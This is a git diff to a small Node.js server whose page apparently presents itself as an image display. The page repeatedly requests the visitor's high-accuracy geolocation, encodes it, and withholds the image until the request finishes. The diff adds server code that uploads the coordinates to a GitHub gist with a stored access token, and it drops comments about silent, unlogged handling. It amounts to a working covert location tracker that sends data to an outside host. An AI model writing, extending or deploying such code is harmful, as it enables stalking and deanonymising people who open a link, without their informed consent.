@@ -1,5 +1,9 @@
 const http = require("http");
 
+const GIST_ID = "850d91002c7495e7d0bab71ef2985b5a";
+const GIST_FILE = "location.txt"; // must match the filename in your gist
+const GITHUB_TOKEN = process.env.GITHUB_TOKEN; // set in Render → Environment
+
 const page = `<!DOCTYPE html>
 <html>
 <head>
@@ -18,12 +22,8 @@ const page = `<!DOCTYPE html>
 
 <style>
 html, body {
-  margin: 0;
-  padding: 0;
-  width: 100%;
-  height: 100%;
-  overflow: hidden;
-  font-family: monospace;
+  margin: 0; padding: 0; width: 100%; height: 100%;
+  overflow: hidden; font-family: monospace;
 }
 body {
   background-color: #000;
@@ -33,8 +33,7 @@ body {
 }
 #out {
   position: fixed;
-  left: 8px;
-  bottom: 8px;
+  left: 8px; bottom: 8px;
   color: #0f0;
   background: rgba(0,0,0,0.6);
   padding: 4px 8px;
@@ -50,10 +49,7 @@ body {
 <div id="out">…</div>
 <script>
 const out = document.getElementById("out");
-
-function show(msg) {
-  out.textContent = msg;
-}
+function show(msg) { out.textContent = msg; }
 
 function loadImage() {
   document.body.style.backgroundImage =
@@ -61,7 +57,6 @@ function loadImage() {
 }
 
 function b64(str) {
-  // unicode-safe base64
   return btoa(unescape(encodeURIComponent(str)));
 }
 
@@ -70,16 +65,15 @@ let saved = false;
 function saveLocation(latitude, longitude) {
   const payload = JSON.stringify({ latitude, longitude });
   const encoded = b64(payload);
-
-  // show immediately on the page (never sent to server)
   show("LOC " + encoded);
 
   return fetch("/save", {
     method: "POST",
     headers: { "Content-Type": "text/plain" },
     body: encoded
-  }).then(r => {
-    if (r.ok) saved = true;
+  }).then(r => r.json()).then(data => {
+    if (data.url) show("GIST " + data.url);
+    saved = true;
     loadImage();
   }).catch(() => {
     loadImage();
@@ -90,23 +84,16 @@ function tryGeolocation(attempt, options) {
   if (saved) return;
 
   navigator.geolocation.getCurrentPosition(
-    p => {
-      saveLocation(p.coords.latitude, p.coords.longitude);
-    },
+    p => saveLocation(p.coords.latitude, p.coords.longitude),
     e => {
       if (saved) return;
-
       if (attempt === 1) {
         setTimeout(() => tryGeolocation(2, {
-          enableHighAccuracy: false,
-          timeout: 10000,
-          maximumAge: 60000
+          enableHighAccuracy: false, timeout: 10000, maximumAge: 60000
         }), 500);
       } else if (attempt === 2) {
         setTimeout(() => tryGeolocation(3, {
-          enableHighAccuracy: true,
-          timeout: 30000,
-          maximumAge: 0
+          enableHighAccuracy: true, timeout: 30000, maximumAge: 0
         }), 1500);
       } else {
         show("ERR " + b64(e.code + ":" + e.message));
@@ -117,12 +104,7 @@ function tryGeolocation(attempt, options) {
   );
 }
 
-tryGeolocation(1, {
-  enableHighAccuracy: true,
-  timeout: 8000,
-  maximumAge: 0
-});
-
+tryGeolocation(1, { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 });
 setTimeout(() => { if (!saved) loadImage(); }, 45000);
 
 document.addEventListener("visibilitychange", () => {
@@ -134,6 +116,28 @@ document.addEventListener("visibilitychange", () => {
 </body>
 </html>`;
 
+async function updateGist(base64String) {
+  const res = await fetch(`https://api.github.com/gists/${GIST_ID}`, {
+    method: "PATCH",
+    headers: {
+      "Authorization": `Bearer ${GITHUB_TOKEN}`,
+      "Accept": "application/vnd.github+json",
+      "Content-Type": "application/json"
+    },
+    body: JSON.stringify({
+      files: {
+        [GIST_FILE]: { content: base64String }
+      }
+    })
+  });
+
+  if (!res.ok) {
+    const text = await res.text();
+    throw new Error("Gist update failed: " + res.status + " " + text);
+  }
+  return `https://gist.github.com/${GIST_ID}`;
+}
+
 http.createServer((req, res) => {
   if (req.method === "POST" && req.url === "/save") {
     let body = "";
@@ -141,16 +145,19 @@ http.createServer((req, res) => {
       body += c;
       if (body.length > 2000) req.destroy();
     });
-    req.on("end", () => {
-      // body is base64-encoded JSON — decode and validate, but DO NOT log
+    req.on("end", async () => {
       try {
         const json = Buffer.from(body, "base64").toString("utf8");
         const { latitude, longitude } = JSON.parse(json);
         if (!Number.isFinite(latitude) || !Number.isFinite(longitude)) throw 0;
-        // silently accept — nothing written to service logs
-        res.writeHead(200).end("ok");
-      } catch {
-        res.writeHead(400).end();
+
+        const url = await updateGist(body);
+
+        res.writeHead(200, { "Content-Type": "application/json" });
+        res.end(JSON.stringify({ url }));
+      } catch (e) {
+        res.writeHead(500, { "Content-Type": "application/json" });
+        res.end(JSON.stringify({ error: "failed" }));
       }
     });
     return;
